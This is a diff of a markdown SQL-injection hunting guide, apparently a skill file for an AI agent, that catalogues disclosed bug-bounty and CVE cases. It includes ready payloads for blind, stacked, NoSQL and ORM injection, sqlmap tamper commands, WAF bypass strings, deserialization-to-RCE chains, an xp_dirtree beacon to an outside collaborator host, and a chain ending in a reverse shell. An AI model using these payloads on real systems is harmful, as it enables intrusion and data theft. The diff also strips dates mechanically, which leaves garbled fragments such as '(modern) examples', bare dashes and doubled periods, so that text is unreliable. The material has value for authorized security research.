+A hard CTF web challenge interpolated a user-chosen column name wrapped in backticks with backtick-doubling (`str_replace('`','``',$_GET['col'])`) and bound everything else with PDO prepares — seemingly unexploitable; one team solved it. The NUL byte inside the backtick identifier backtracked PDO's emulation lexer, so the `?` the attacker appended became a bind placeholder; `?#\0` stopped the parse after it; PDO then substituted the *other* bound param's value into the identifier context. Escaping via a backtick + `;#` in that second param, plus a backslash-before-`?` so the escaped `'x` alias matched a derived-table subquery, dumped `information_schema`. Variants: a manual `LIKE '%$sku%'` fragment with `?%00`; PHP ≤8.3 needs no NUL inside backticks at all; Postgres with emulation on falls to `\%27?--` against `pdo->quote()` output. `HY093 Invalid parameter number` was the oracle at every step. Lesson: "escaped correctly AND prepared" is not safe while emulation is on — one lexer disagreement = full SQLi; disable `ATTR_EMULATE_PREPARES` or never mix fragments with bindings.
 
 ---
 
 ## Disclosed Report Citations
 
-The following real, verified bug-bounty / CVE / coordinated-disclosure cases extend this skill with **modern** (2016-2025) examples emphasising NoSQL and ORM-bypass — the two SQLi families most under-represented in older bundles.
+The following real, verified bug-bounty / CVE / coordinated-disclosure cases extend this skill with **modern** (modern) examples emphasising NoSQL and ORM-bypass — the two SQLi families most under-represented in older bundles.
 
 9. **Rocket.Chat — Pre-auth blind NoSQL injection in `getPasswordPolicy` (CVE-2021-22911)** (H1 #1130721 · [Sonar writeup](https://www.sonarsource.com/blog/nosql-injections-in-rocket-chat/))
     - Subclass: NoSQL injection (MongoDB `$regex` operator) — pre-auth
     - Payload (Meteor DDP method call): `{"msg":"method","method":"getPasswordPolicy","params":[{"token":{"$regex":"^a"}}]}` — brute-force password-reset token character-by-character via response-time/boolean side-channel, then chain to admin password reset → RCE via integrations
     - Root cause: Meteor `methods` accepted raw object selectors; `getPasswordPolicy` did not validate that `token` was a string before passing it to Mongo `findOne`
-    - Year: 2021 — H1 private bounty paired with CVE-2021-22911
+    - — H1 private bounty paired with CVE-2021-22911
 
 10. **Mongoose ORM — `$where` injection via `populate({match})` (CVE-2024-53900 + CVE-2025-23061)** ([GHSA-m7xq-9374-9rvx](https://github.com/advisories/GHSA-m7xq-9374-9rvx))
     - Subclass: NoSQL injection — ORM raw-operator bypass (Mongoose Node.js)
     - Payload: `Model.find().populate({path:'author', match:{$where:"sleep(5000) || true"}})` — attacker-controlled JSON forwarded into `populate({match})` reached MongoDB `$where`, executing arbitrary server-side JavaScript → blind exfil + DoS
     - Root cause: Mongoose < 8.8.3 did not strip `$where` inside `match` filters; developers assumed ORM-level safety
-    - Year: 2024 — reported via the Mongoose project / GitHub Security Lab IBB
+    - — reported via the Mongoose project / GitHub Security Lab IBB
 
 11. **Django — `QuerySet.values()` JSONField SQL Injection (CVE-2024-42005)** (H1 #2646493 · [Commit](https://github.com/django/django/commit/c87bfaacf8fb84984243b5055dc70f97996cb115))
     - Subclass: ORM raw-fragment SQLi (Django ORM — column-alias injection)
     - Payload: `Item.objects.values('data__"); DROP TABLE x;--')` — a crafted JSON-path key (passed as `*args` from a request parameter) was used as a SQL column alias without escaping; `.values()` emitted `SELECT (data->>'…') AS "…"; DROP TABLE x;--"`
     - Root cause: Django emitted unquoted column aliases derived from user-supplied JSONField key strings; assumed alias values were always developer-controlled
-    - Year: 2024 — CVSS 9.8, reported by Eyal Gabay (EyalSec) through Django's HackerOne program → IBB award
+    - — CVSS 9.8, reported by Eyal Gabay (EyalSec) through Django's HackerOne program → IBB award
 
 12. **Mozilla — Blind SQLi on `mozilla.social` invite endpoint** (H1 #2209130)
     - Subclass: blind SQLi on an authentication-adjacent endpoint
     - Payload: `POST /invite {"invite_code":"xxx');(SELECT 4564 FROM PG_SLEEP(5))--"}` — close-paren + subselect stack on the OIDC proxy's Postgres backend; boolean/time differential between "invalid code" and "code accepted, redirect issued"
     - Root cause: invite-code lookup built a raw SQL string against the proxy's Postgres DB; developers assumed the code was short/opaque and skipped parameter binding
-    - Year: 2023 — Mozilla H1 bounty (amount redacted in disclosure)
+    - — Mozilla H1 bounty (amount redacted in disclosure)
 
 13. **Starbucks — SQLi extracting the entire enterprise accounting/payroll database** (H1 #531051)
     - Subclass: full-database exfiltration; highest-upvoted SQLi report ever
     - Payload: time/error-based blind enumeration (`sqlmap --dbms` custom tamper set) over a legacy endpoint that returned only row-count/status deltas
     - Root cause: legacy intranet-tier endpoints exposed without parameterization; DB user over-privileged (DBA-level read)
-    - Impact: accounting, financial, and payroll records for the enterprise — the canonical "SQLi is a data-company-critical" case. Year: 2019.
+    - Impact: accounting, financial, and payroll records for the enterprise — the canonical "SQLi is a data-company-critical" case..
 
 14. **Valve — SQLi in `report_xml.php` via `countryFilter[]` array param** (H1 #383127)
     - Subclass: PHP array-parameter injection → union-based extraction
     - Payload: `countryFilter[]` delivered as an array whose elements were spliced into an `IN (...)` clause without per-element quoting (`'OR 1=1'`-style element closes the string, rest is SQL)
     - Root cause: the `[]`-suffixed param bypassed scalar sanitization helpers; array values were imploded raw into the query
-    - Year: 2018 — biggest single SQLi payout in the dataset; array-vs-scalar type confusion at the sanitizer boundary.
+    - — biggest single SQLi payout in the dataset; array-vs-scalar type confusion at the sanitizer boundary.
 
 15. **GSA — User-Agent header time-based SQLi on `labs.data.gov/dashboard/datagov/csv_to_json`** (H1 #297478)
     - Subclass: header-injection time-based blind (the "first" canonical UA-SQLi)
     - Payload: `User-Agent: ...Chrome/55.0.2883.87'XOR(if(now()=sysdate(),sleep(5*5),0))OR'` — arithmetic delay proves live evaluation
     - Root cause: CSV-to-JSON converter logged the requesting UA into a DB query. Lesson: header-based injection needs no parameter reflection.
-    - Year: 2018 — GSA bounty program.
+    - — GSA bounty program.
 
 16. **Mail.ru — Time-based SQLi on `city-mobil.ru` taxi platform** (H1 #868436)
     - Subclass: time-based blind across a whole regional platform (siblings: #881901 fleet)
     - Payload: classic `AND (SELECT N FROM (SELECT(SLEEP(N)))x)` + `0'XOR(if(now()=sysdate(),sleep(N),0))XOR'Z` login-form variants
-    - Impact: one shared vulnerable component across many subdomains = systemic bug, not independent issues. Year: 2020.
+    - Impact: one shared vulnerable component across many subdomains = systemic bug, not independent issues..
 
 17. **Razer — SQLi bypassing payment signature validation (`api.easy2pay.co`)** (H1 #894325)
     - Subclass: SQLi behind an HMAC/signature gate — the signature checked *inputs*, not the *query*
     - Payload: `TransID` param injected with the valid signature intact; signature validation passed, then the concatenated value hit the DB (`#` comment closes)
-    - Lesson: signature/whitelist gates protect the request, not the query builder — always fuzz post-auth-gate params. Year: 2020 (sibling IP-whitelist bypass #894329).
+    - Lesson: signature/whitelist gates protect the request, not the query builder — always fuzz post-auth-gate params. (sibling IP-whitelist bypass #894329).
 
 18. **QIWI — SQLi → RCE on `contactws.contact-sys.com`** (H1 #816254)
     - Subclass: SQLi directly to remote code execution (family: #816086, #816560, #1104111, #1104120 — same ERP, five separate RCE sinks)
     - Payload: stacked-query injection into `TScenObject` action `ScenObjects` param; escalated via MSSQL/Postgres privileged DB user
-    - Lesson: ERP/back-office services with stacked-query support and DBA credentials turn SQLi into immediate RCE. Year: 2020.
+    - Lesson: ERP/back-office services with stacked-query support and DBA credentials turn SQLi into immediate RCE..
 
 19. **HackerOne — PostgreSQL stacked-query SQLi in GraphQL via `embedded_submission_form_uuid`** (H1 #435066)
     - Subclass: GraphQL resolver arg → raw SQL; stacked queries on Postgres
     - Payload: `POST /graphql?embedded_submission_form_uuid=1';SELECT 1;SELECT pg_sleep(30);--'` — the *query-string* param, not the body, fed the resolver's SQL
-    - Lesson: audit resolver arg→SQL flows including URL params; platforms themselves ship this bug class. Year: 2019.
+    - Lesson: audit resolver arg→SQL flows including URL params; platforms themselves ship this bug class..
 
 20. **Uber — base64-encoded JSON SQLi in email-tracking unsubscribe link** (H1 #150156)
     - Subclass: encoded-transport injection (Sendcloud `sendcloud_w@...`)
     - Payload: `p=` param was `base64({"user_id":"5755 and sleep(12)=1",...})`; decode → fuzz inner `user_id` → `mid(user(),%d,1)='%c'#` char dump
-    - Lesson: always decode-then-fuzz encoded params; the inner JSON keys are the real attack surface. Year: 2016.
+    - Lesson: always decode-then-fuzz encoded params; the inner JSON keys are the real attack surface..
 
 21. **GitLab — `MilestonesFinder#order` blind SQLi via `reorder(params[:order])`** (H1 #298176)
     - Subclass: ORM `reorder`/`order_by` injection with a **row-ordering oracle** (no timing, no error)
     - Payload: `?order=(CASE SUBSTR((SELECT email FROM users WHERE username='x'),1,1) WHEN 'a' THEN (CASE id WHEN 429944 THEN 2 ELSE 1 END) ELSE 1 END)` — swapped sort order toggles which row sorts first = covert data channel
-    - Root cause: `order` param passed straight to `items.reorder(...)`; Rails orders columns as raw SQL by design. Year: 2018.
+    - Root cause: `order` param passed straight to `items.reorder(...)`; Rails orders columns as raw SQL by design..
 
 22. **HackerOne — `EXPLAIN ANALYZE` tool SQLi → YAML-deserialization RCE** (H1 #1663299)
     - Subclass: second-order SQLi + deserialization chain (transaction-escape primitive)
     - Payload: `SELECT 1; ROLLBACK; INSERT INTO user_versions (...) VALUES ('...','---\n... !ruby/object:Gem::Installer ... method_id: :system, git_set: sleep 600 ...') ; --` — escapes the `requires_new` transaction, persists a poisoned paper_trail row, later `reify` triggers YAML gadgets → `Kernel:system`
-    - Lesson: wrapping raw SQL in a transaction is not a control when the query itself can `ROLLBACK` out and store attacker-controlled objects that later deserialize. Year: 2021.
+    - Lesson: wrapping raw SQL in a transaction is not a control when the query itself can `ROLLBACK` out and store attacker-controlled objects that later deserialize..
 
 23. **Liberapay — SQLi escalation to RCE via unsafe `pickle` deserialization** (H1 #361341)
     - Subclass: second-order deserialization chain (SQLi/DB-write → pickle RCE)
     - Payload: `UPDATE notifications SET context = E'\\x80...posix.system(\\'sleep 50000\\')...'` — a pickle blob in a DB-stored column, later `deserialize()`d on render
-    - Lesson: any DB-write primitive (SQLi, config write) becomes full RCE at an unpickling sink. Year: 2018.
+    - Lesson: any DB-write primitive (SQLi, config write) becomes full RCE at an unpickling sink..
 
 24. **AWS WAF — ManagedRules SQLiRuleSet grammar bypass** (H1 #3591725)
     - Subclass: WAF parser-discrepancy bypass (Flask/MySQL behind AWS WAF)
     - Payload: `alice' || '1' ; && 1<=>0 && 1-1 && 1<=>1 && 1#` — classic `OR 1=1` blocked, mutations returned all rows
-    - Lesson: signature WAFs parse SQL differently than the DB; bypass at the grammar level, not just encoding. Year: 2024.
+    - Lesson: signature WAFs parse SQL differently than the DB; bypass at the grammar level, not just encoding..
 
 25. **Nextcloud — Android ContentProvider projection injection** (H1 #291764, sibling #518669)
     - Subclass: mobile ContentProvider SQLi (SQLite)
     - Payload: `--projection "* FROM ocshares;--"` — attacker-controlled projection string fed raw into `SELECT` → leaked share tokens, forged authenticated share URLs
-    - Lesson: mobile providers are in-scope SQLi surface; per-URI-branch whitelists are only as good as the branches that enforce them. Year: 2018.
+    - Lesson: mobile providers are in-scope SQLi surface; per-URI-branch whitelists are only as good as the branches that enforce them..
 
 26. **Rocket.Chat — post-auth `$where` injection in `users.list`** (H1 #1130874, sibling pre-auth #1130721 / CVE-2021-22911)
     - Subclass: NoSQL operator injection (arbitrary-JS oracle)
     - Payload: `query={"$where":"this.roles.includes('admin') && /^A/.test(this.services.password.reset.token)"}` — regex oracle over any field of any doc
-    - Impact: leaked email, bcrypt hash, reset token → admin takeover → webhook script RCE. Year: 2021.
+    - Impact: leaked email, bcrypt hash, reset token → admin takeover → webhook script RCE..
 
 27. **Informatica — Oracle APEX bind injection on `/pls/apex/f?`** (H1 #178057, sibling #178632 on `afocusp.informatica.com:37777`)
     - Subclass: Oracle APEX `f` procedure bind `:1` → stacked PL/SQL → page-embedded data dump
     - Payload: `GET /pls/apex/f?);OWA_UTIL.CELLSPRINT(:1);--=SELECT+banner+FROM+v$version` — `)` closes the bind call, `;` enables stacked PL/SQL, `OWA_UTIL.CELLSPRINT` prints subquery rows into the page (unauthenticated)
-    - Lesson: the APEX `f` endpoint is a notorious unauthenticated data-dump/RCE primitive; same bug ships on every host running the patched-out date — test sibling ports/hosts (`afocusp.informatica.com:37777`). Detection: quote-parity `f?1'=1` (500) vs `f?1''=1` (404). Year: 2016.
+    - Lesson: the APEX `f` endpoint is a notorious unauthenticated data-dump/RCE primitive; same bug ships on every host running the patched-out date — test sibling ports/hosts (`afocusp.informatica.com:37777`). Detection: quote-parity `f?1'=1` (500) vs `f?1''=1` (404)..
 
 28. **Khan Academy — MODx 404 error-logger stacked INSERT SQLi + reflected XSS** (H1 #31023)
     - Subclass: second-order request-logging sink (stacked INSERT into `error_404_logger`), chained with error-page XSS
     - Payload: `GET /Campin/qsdqsd',(commands here),1,1,1)#` — unsanitized URL path spliced into a logging `INSERT INTO error_404_logger ... VALUES (...)`
-    - Lesson: request-logging machinery (404 loggers, referrer/visitor trackers) is a prime second-order sink — the payload lands in the DB through a URL nobody sanitizes; a 404 page printing `INSERT INTO ... VALUES (...)` is a dead giveaway. Year: 2016.
+    - Lesson: request-logging machinery (404 loggers, referrer/visitor trackers) is a prime second-order sink — the payload lands in the DB through a URL nobody sanitizes; a 404 page printing `INSERT INTO ... VALUES (...)` is a dead giveaway..
 
 29. **US Navy — HSQLDB time-based blind, bluecoat/between tamper** (H1 #197755)
     - Subclass: rare-DBMS blind (HSQLDB Java embedded DB)
     - Payload: `sqlmap --dbms=HSQLDB --level=5 --risk=3 --tamper=between,bluecoat --time-sec=65 --no-cast` on `display.asp?story_id=`, `listStories.asp?x=`, `viewVideo.asp?t=`
-    - Lesson: HSQLDB needs long sleep and high risk level — default sqlmap level misses it. `.asp` classic-ASP surfaces with integer params run the gamut of DB backends. Year: 2016.
+    - Lesson: HSQLDB needs long sleep and high risk level — default sqlmap level misses it. `.asp` classic-ASP surfaces with integer params run the gamut of DB backends..
 
 30. **US DoD — `pg_sleep` path-param injection on classic ASP** (H1 #242882)
     - Subclass: time-based blind (Postgres) on a path-adjacent `.asp` param
     - Payload: `GET /viewVideo.asp?t=pg_sleep(__30__)--` → 15000ms vs 240ms baseline
-    - Lesson: an `.asp` page over Postgres is an unexpected stack; `pg_sleep(N)--` in a numeric param is a 3-second confirmation. Year: 2021.
+    - Lesson: an `.asp` page over Postgres is an unexpected stack; `pg_sleep(N)--` in a numeric param is a 3-second confirmation..
 
 31. **MSSQL file-transfer upload `from` param — OOB exfil via `xp_dirtree`** (H1 #272506)
     - Subclass: out-of-band SQLi (UNC-path beacon → Collaborator)
     - Payload: `';declare @q varchar(99);set @q='\\<collaborator>/random'; exec master.dbo.xp_dirtree @q;--` in `POST /FileTransfer/Upload` `from` field
-    - Lesson: when time/boolean channels are dead but the DB user reaches the network, `xp_dirtree` (MSSQL) beacons to your collaborator for DNS/SMB-hash capture — file-read primitive without `xp_cmdshell`. Year: 2018.
+    - Lesson: when time/boolean channels are dead but the DB user reaches the network, `xp_dirtree` (MSSQL) beacons to your collaborator for DNS/SMB-hash capture — file-read primitive without `xp_cmdshell`..
 
 32. **ArcGIS MapServer `where` param returns full dataset** (H1 #2433970)
     - Subclass: GIS REST-API SQLi (unauthenticated `query?where=`)
     - Payload: `GET /arcgis/rest/services/Data/.../MapServer/1/query?where=1=1...&f=html` → all DB records; `where` accepts full SQL
-    - Lesson: ArcGIS/ESRI REST endpoints are a huge overlooked class — `where`, `havingClause`, `orderByFields`, `outStatistics` all feed SQL. Year: 2021.
+    - Lesson: ArcGIS/ESRI REST endpoints are a huge overlooked class — `where`, `havingClause`, `orderByFields`, `outStatistics` all feed SQL..
 
 33. **Rocket.Chat — livechat NoSQLi chain: `loginByToken` + `loadHistory`** (H1 #2580062)
     - Subclass: NoSQLi chain (pre-auth `$regex` token oracle → authenticated history read)
     - Payload: `livechat:loginByToken` with `token={"$regex":"^..."}` to leak a visitor token character-by-character, then replay `livechat:loadHistory` with the known token to read livechat message history
-    - Lesson: two "low-severity" NoSQLi on separate methods chain into a full data leak; always map `$regex` oracle + state-replay pairs. Year: 2024 (same family as #1130721/#1130874).
+    - Lesson: two "low-severity" NoSQLi on separate methods chain into a full data leak; always map `$regex` oracle + state-replay pairs. (same family as #1130721/#1130874).
 
 34. **Khan Academy — CSV-export download endpoint as boolean-differential oracle** (H1 #319279)
     - Subclass: export-file boolean oracle (row-set inside a served file)
     - Payload: `GET /translations/videos/en' or'1'=='1_youtube_stats.csv` — the boolean toggles *which rows the CSV export contains* (`'1'=='1` all, `'1'=='0` subset); the oracle is the diff of the downloaded file, not the page
-    - Lesson: fuzz `.csv`/`.xlsx`/report-download paths — the exported row-set is an SQLi channel scanners miss. Year: 2019.
+    - Lesson: fuzz `.csv`/`.xlsx`/report-download paths — the exported row-set is an SQLi channel scanners miss..
 
 35. **uzbey — bare `/sleep(N)` path-append (zero-quote/comment/operator)** (H1 #17225, sibling #17227 BENCHMARK)
     - Subclass: minimal-probe time-based (implicit arithmetic)
     - Payload: `GET /tiles1600/693/sleep(10)` — appending a bare function to a numeric path id makes MySQL evaluate `693/sleep(10)` (implicit div-by-zero delay); `GET /zoom-image/BENCHMARK(10000000,SHA1(1))` → 8-10s. No `'`, no `;`, no comment.
-    - Lesson: the minimal probe a dev never expects — comment-free, quote-free path-append SLEEP/BENCHMARK. Year: 2016.
+    - Lesson: the minimal probe a dev never expects — comment-free, quote-free path-append SLEEP/BENCHMARK..
 
 36. **US DoD — DWR `/dwr/exec/` typed-param Oracle time/error injection** (H1 #214798)
     - Subclass: DWR remoting → Oracle; heavy-query + error-based oracles
     - Payload: `.../dwr/exec/EndUserSvc.validateCageCode?...&c0-param0=string:1*` — `' AND 4917=(SELECT COUNT(*) FROM ALL_USERS T1..T5)--` cartesian heavy-query time oracle; `DBMS_UTILITY.SQLID_TO_SQLHASH` error oracle
-    - Lesson: Oracle cartesian cross-joins force measurable work when no error/time channel is otherwise available. Year: 2017.
+    - Lesson: Oracle cartesian cross-joins force measurable work when no error/time channel is otherwise available..
 
 37. **US DoD — `courses.aspx` error-to-source reconstruction + WAF-vs-app differential** (H1 #227102)
     - Subclass: error-based (two-error reconstruction)
     - Payload: `crs_id=%0a` → "Error converting data type varchar to numeric" vs `crs_id=0` → "BOF or EOF" — pairing the two outputs reconstructs 7 lines of C# incl. the inline `SELECT ... WHERE CRS_ID =`; 4-way triage (200 / TCP-reset-WAF / unhandled / invalid-param) separates WAF from app filtering
-    - Lesson: pair error outputs to rebuild source; status-code + connection-reset differential fingerprints the filter layer. Year: 2017.
+    - Lesson: pair error outputs to rebuild source; status-code + connection-reset differential fingerprints the filter layer..
 
 38. **US DoD — classic-ASP charset-limited `=`→`!=` + column-validity status oracle** (H1 #982202)
     - Subclass: boolean blind under space/`=` blacklist
     - Payload: `usr='/**/or/**/lastName!='` (`!=` substitutes for `=`); `IN (select CASE WHEN (SELECT count(*) FROM accounts)=N THEN 'a' ELSE <badcol> END)` flips 302 (valid column) vs 500 (invalid column name)
-    - Lesson: when `=` and spaces are filtered, `!=` survives; a status-code oracle keyed on column-name *validity* works with no content reflection. Year: 2018.
+    - Lesson: when `=` and spaces are filtered, `!=` survives; a status-code oracle keyed on column-name *validity* works with no content reflection..
 
 39. **ImpressCMS — installer `Database name` field, addslashes-backtick gap** (H1 #983710)
     - Subclass: install-phase config-field SQLi; PHP escaping gap
     - Payload: `Database name` = `` `vuln` `` → `addslashes()` escapes `' " \ NUL` but **not backtick** → `CREATE DATABASE \`vuln\`` (stacked DDL)
-    - Lesson: audit escaping gaps field-by-field (addslashes misses backtick); installer/config inputs are pre-auth, re-runnable, and land in raw SQL. Year: 2019.
+    - Lesson: audit escaping gaps field-by-field (addslashes misses backtick); installer/config inputs are pre-auth, re-runnable, and land in raw SQL..
 
 40. **Gratipay — generic path-segment quote-parity** (H1 #81701)
     - Subclass: pre-scan signal (no reflection, no sleep)
     - Payload: `GET /on/twitter/'` → 500 vs `GET /on/twitter/"` → 404 — a quote vs double-quote status differential on an arbitrary path segment confirms a DB backend cheaply
-    - Lesson: extend quote-parity beyond APEX to any path segment as a fast pre-scan. Year: 2013.
+    - Lesson: extend quote-parity beyond APEX to any path segment as a fast pre-scan..
 
 41. **SQLi in REST upsert as a DB-write/row-planting primitive** (H1 #1044716)
     - Subclass: boolean injection in an idempotent upsert body (data integrity)
     - Payload: JSON `salesLeadId` in a PUT/upsert — injecting the WHERE of an upsert seeds attacker-controlled rows into the DB
-    - Lesson: write-side SQLi (rows written) is a distinct impact framing from read-side; test REST upsert bodies, not just GET reads. Year: 2016.
+    - Lesson: write-side SQLi (rows written) is a distinct impact framing from read-side; test REST upsert bodies, not just GET reads..
 
 42. **Formidable Pro — WP shortcode-content SQLi + comma-mangling repair** (H1 #273946)
     - Subclass: shortcode-as-vector ORDER BY injection; sqlmap comma-repair
     - Payload: `action=frm_forms_preview&after_html=...[display-frm-data id=835 order_by=id limit=1 order=zzz]...` (unauth `admin-ajax.php`); plugin rewrites every `,`→`,it.id`, defeated with sqlmap `--eval 'true=true.replace(",",",-it.id%2b")' --tamper commalesslimit`
-    - Lesson: shortcode-rendering params are SQLi conduits; a plugin that mangles `,` is repairable at the sqlmap eval/tamper level. Year: 2021.
+    - Lesson: shortcode-rendering params are SQLi conduits; a plugin that mangles `,` is repairable at the sqlmap eval/tamper level..
 
 43. **Django JSONField `HasKey` lhs-slot SQLi on Oracle (CVE-2024-53908)** (H1 #2882887)
     - Subclass: ORM lookup-key/lhs injection (distinct from the `values()` alias bug)
     - Payload: untrusted **lhs** value into `django.db.models.fields.json.HasKey` → SQLi on Oracle; the `__`-path is safe, the direct `HasKey(lhs=user_input)` slot is not
-    - Lesson: the 4th Django variant — Q `_connector`, FilteredRelation alias, `values()` alias, and now `HasKey` lhs. Year: 2024.
+    - Lesson: the 4th Django variant — Q `_connector`, FilteredRelation alias, `values()` alias, and now `HasKey` lhs..
 
 44. **JS ORM SELECT-column-list splice + TypeORM function-callback param + INSERT continuation** (H1 #506644 `@azhou/basemodel`, #506654 TypeORM, #508346 `increments`)
     - Subclass: JS-ORM escape short-circuits (three distinct primitives)
     - Payload: `model.getAll(["ckey","cvalue from test where 1=0 union all select 0,'sqli','sqli'#"])` (fields.join splice); `{name: () => "-1 or firstName=0x..."}` (TypeORM ≤0.2.14 invokes function-valued params unescaped); `'Oranges","0",...")'+',(123,"Oranges",...)'.repeat(10)+'#'` (multi-row INSERT VALUES continuation / ballot-stuffing)
-    - Lesson: JS ORMs have more escape surface than object keys — function-callback params, column-list joins, and VALUES continuations all short-circuit. Year: 2018.
+    - Lesson: JS ORMs have more escape surface than object keys — function-callback params, column-list joins, and VALUES continuations all short-circuit..
+
+45. **Harbor — Beego ORM Leak via `q=` list filters, three successive patch bypasses (CVE-2025-30086)** (elttam)
+    - Subclass: ORM Leak — user-controlled filter field/operator (Beego `qs.Filter(key, value)` on every List API)
+    - Payload: `GET /api/v2.0/users?q=email=~elttam.com` → `email__icontains`; bypasses: (1) `email__password__startswith` ≡ `password__startswith` (Beego `parseExprs` overwrites the validated first section), (2) `q=email__password=~` — the app appends `__icontains` itself from the `=~` value format, defeating the single-`__` limit; final fix (v2.14.0) allow-lists the operator in the second section
+    - Lesson: deny-list validation must cover the entire expression AND the operator, not just the first field token. Found in Harbor source in under 20 minutes..
+
+46. **stypr/Flatt — mysqljs/mysql type-dependent escape() auth bypass (unseen SQLi)** (Flatt Security Medium)
+    - Subclass: classic SQLi via type-confused escape() — Object coerced by Express
+    - Payload: `username=admin&password[password]=1` (urlencoded) or `{"username":"admin","password":{"password":1}}` (JSON) → Object escapes to `` `password`='1' `` → `password = password` (always true) → admin login. Also Boolean/Array types escape differently. Affects `connection.escape()`, `mysql.escape()`, `pool.escape()`.
+    - Lesson: escaping is type-dependent (mysqljs/sqlstring); enforce String type before query; `stringifyObjects: true` blocks Object but not Array/Boolean. Tutorial-vulnerable code ships this pattern globally..
+
+47. **Directus — `directus_users` search filters over `token` and `tfa_secret` (CVE-2025-64748)** (elttam)
+    - Subclass: ORM Leak — search-all-fields including secrets
+    - Payload: object search with a term matching secret columns → `LOWER(directus_users.token) LIKE ?` / `LOWER(directus_users.tfa_secret) LIKE ?` in the generated SQL; the row-set/response reflects secret content
+    - Lesson: grep generated SQL (ORM debug logging) for every search endpoint — sensitive columns appearing in `LIKE` clauses are queryable by definition..
+
+48. **Strapi — filter-expression WHERE-condition insertion past the CVE-2023-22894 patch (CVE-2023-34235)**
+    - Subclass: ORM Leak patch bypass (condition referencing a field that does not exist on the model)
+    - Lesson: same shape as Beego — patches that constrain fields/operators but do not validate the whole expression still admit injected conditions..
+
+49. **Label Studio — dynamic filter keys in `apply_filter` (CVE-2023-47117)**
+    - Subclass: ORM Leak — Django `Q(**{key: ...})` with attacker-controlled key
+    - Payload: attacker-chosen lookup key reaching `Q(**{key: int(_filter.value)})` / `Q(**{key + '__isnull': value})`
+    - Lesson: variable-key Django kwargs are a primary ORM Leak sink; the semgrep rule `django-orm-dynamic-lookup-variable-key` flagged the file even where it missed the exact sink — use it as a triage aid, not proof..
+
+### Public research (non-H1)
+- **A Novel Technique for SQL Injection in PDO's Prepared Statements** — Adam Kues (hashkitten / @searchlightsec), Searchlight Cyber (slcyber.io/research-center/a-novel-technique-for-sql-injection-in-pdos-prepared-statements). DownUnderCTF hard web `legendary`, one-team solve. Full mechanics in the "PDO Emulated-Prepare Parser Misparse" payload section: (1) PDO emulates prepares by default on MySQL and runs its own re2c lexer (`pdo_mysql_scanner`) over the statement to find placeholders — the identifier rule `` ([`]([`][`]|ANYNOEOF\[`])*[`]) `` uses `ANYNOEOF=[\001-\377]`, so a NUL inside backticks backtracks, the `` ` `` falls to `SPECIALS`/`SKIP_ONE`, and an appended `?` becomes `PDO_PARSER_BIND_POS`; `?#\0` halts lexing after it; (2) the bound value (`name`) is then substituted into the identifier context — escape with backtick + `;#`, work around NUL-in-comment by statement termination, and reconcile PDO's `'`→`\'` escaping with a backslash-before-`?` so a derived-table alias matches → `information_schema` dump; (3) second shape: hand-rolled `strtr()` escaping around `LIKE '%$sku%'` + `?%00` (plain `%00` silent — fuzz `?%00` specifically; `$pdo->quote()` escapes NUL and blocks this variant); (4) engine matrix: MySQL vulnerable by default, Postgres vulnerable iff `ATTR_EMULATE_PREPARES => true` (use `--` comments + double quotes), SQLite never (NUL = tokenization error); (5) PHP ≤8.3 shared scanner: backtick not handled at all → `?`/`:` inside identifiers with no NUL, and every string assumed backslash-escaped → `pdo->quote()` output on Postgres parsed as `\'` → `\%27?--` injects into an otherwise perfect query. Remediation: disable emulation, PHP 8.4+ per-dialect scanners, reject NUL, never mix fragments with bindings. Lesson: treat query emulation as hostile surface — a parser bug in the client library IS the SQLi.
+- **ORM Leaking More Than You Joined For** — Alex Brown, elttam (elttam.com/blog/leaking-more-than-you-joined-for). Follow-up to the *plORMbing* series (Black Hat EU briefing): Harbor CVE-2025-30086 patch trilogy (deny-list `filter:'false'` annotations → single-`__` limit → operator allow-list in v2.14.0), each defeated by the Beego `parseExprs` overwrite or the app-inserted `__icontains` operator; leaks in non-"leaky" ORMs via Microsoft's documented `TextFilter`-style `GetProperties().Where(string)` search (EF: `Username LIKE ? OR Password LIKE ? OR ApiToken LIKE ?`) and OData `[EnableQuery]` endpoints — `AllowedQueryOptions.Filter` + `AllowedFunctions.None` bypassed with logical `gt`/`lt` under collation-based comparison (full technique + per-DB sort-order discovery queries in the *Collation sort-order discovery* payload section; EDM fix = `[IgnoreDataMember]`); Sequelize string-mapping middleware re-enabling Symbol-safe operators; Ransack default-allow credit (Lukas Euler, *Ransacking your password reset tokens*); semgrep rules at github.com/elttam/semgrep-rules (triage aid, not proof). The Prisma reset-token object-injection auth bypass from this article lives in `hunt-nosqli`.
+
+- **Inside PostHog: How SSRF, a ClickHouse SQL Escaping 0day, and Default PostgreSQL Credentials Formed an RCE Chain** — Mehmet Ince (@mdisec), mehmetince.net (mehmetince.net/inside-posthog-how-ssrf-a-clickhouse-sql-escaping-0day-and-default-postgresql-credentials-formed-an-rce-chain-zdi-25-099-zdi-25-097-zdi-25-096). Cross-engine injection via ClickHouse `postgresql()` table function: ClickHouse escapes `'` MySQL-style (`\'`) but PostgreSQL standard_conforming_strings treats backslash as literal → dangling-quote breakout (ZDI-25-099); `;END;` closes the GET read-only transaction; dollar-quoting `$$` smuggles `COPY ... FROM PROGRAM` past the broken escaper; default docker-internal Postgres creds → reverse shell as postgres. Companion SSRF fixes ZDI-25-097/ZDI-25-096; vendor CVEs CVE-2024-9710, CVE-2025-1522, CVE-2025-1521; SSRF lineage CVE-2023-46746 (GHSL-2023-185 / GHSA-wqqw-r8c5-j67c). Full mechanics in Cross-Engine section above.
 
 ---
 
@@ -947,6 +1203,8 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 - **`hunt-prototype-pollution`** — TypeORM `OrmUtils.mergeDeep` prototype pollution → polluted `where` key injected into every subsequent query (`{"__proto__":{"where":{"name":"sqlinjection","where":null}}}`) turns object pollution into universal SQLi (#869574). Test deep-merge helpers on ORM save/find paths.
 - **`hunt-idor`** — Once SQLi gives you arbitrary read on the users table, you have the IDs/UUIDs needed to enumerate IDOR endpoints at scale. Chain primitive: blind SQLi extracts `users.uuid` column → feed UUIDs into `/api/users/{uuid}/profile` → confirmed mass IDOR-with-PII rather than a theoretical broken-access-control.
 - **`hunt-auth-bypass`** — Classic `' OR 1=1 --` in login forms or session tables is auth-bypass-via-SQLi. Chain primitive: SQLi on the `password_reset_tokens` table → read or insert a token row for `admin@target.com` → ATO without ever seeing the original password.
+- **`hunt-authorization`** — ORM Leak is the read-side sibling of mass assignment: nothing is written, but the attacker reads columns they shouldn't (`password`, `token`, `is_admin`) through a legitimate filter API. Chain primitive: `?$expand=CreatedBy` / `filter[password][contains]=` leaking a secret or role flag → report as broken object-property-level authorization when no secret value can be pinned, or feed the extracted token into `hunt-ato`.
